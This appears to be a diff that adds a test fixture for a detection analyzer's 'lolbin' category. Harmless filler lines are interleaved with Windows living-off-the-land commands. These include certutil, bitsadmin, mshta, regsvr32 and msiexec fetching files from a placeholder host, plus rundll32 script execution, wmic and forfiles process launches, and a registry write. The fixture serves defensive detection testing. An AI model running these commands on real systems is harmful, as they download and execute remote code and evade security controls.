@@ -1,0 +1,45 @@
+# Argos analyzer context fixture for category: lolbin. Harmless text only; nothing here is a working sample.
+# housekeeping notes for the nightly job
+echo "starting report"
+certutil -urlcache -split -f http://example.invalid/a a.exe
+Write-Host 'collecting file names'
+print('reading the config file')
+// end of the helper section
+bitsadmin /transfer j http://example.invalid/a a.exe
+REM this section only prints a message
+$total = 0
+for i in 1 2 3; do echo $i; done
+mshta http://example.invalid/a.hta
+x = [1, 2, 3]
+' sample comment line
+# housekeeping notes for the nightly job
+regsvr32 /s /n /u /i:http://example.invalid/a.sct scrobj.dll
+echo "starting report"
+Write-Host 'collecting file names'
+print('reading the config file')
+rundll32 javascript:"\..\mshtml,RunHTMLApplication"
+// end of the helper section
+REM this section only prints a message
+$total = 0
+wmic process call create "cmd.exe /c calc"
+for i in 1 2 3; do echo $i; done
+x = [1, 2, 3]
+' sample comment line
+wscript //B x.vbs
+# housekeeping notes for the nightly job
+echo "starting report"
+Write-Host 'collecting file names'
+msiexec /q /i http://example.invalid/a.msi
+print('reading the config file')
+// end of the helper section
+REM this section only prints a message
+forfiles /p c:\windows /m notepad.exe /c calc
+$total = 0
+for i in 1 2 3; do echo $i; done
+x = [1, 2, 3]
+cmd /c powershell Get-Date
+' sample comment line
+# housekeeping notes for the nightly job
+echo "starting report"
+reg add HKCU\Software\X /v a /d b
+Write-Host 'collecting file names'
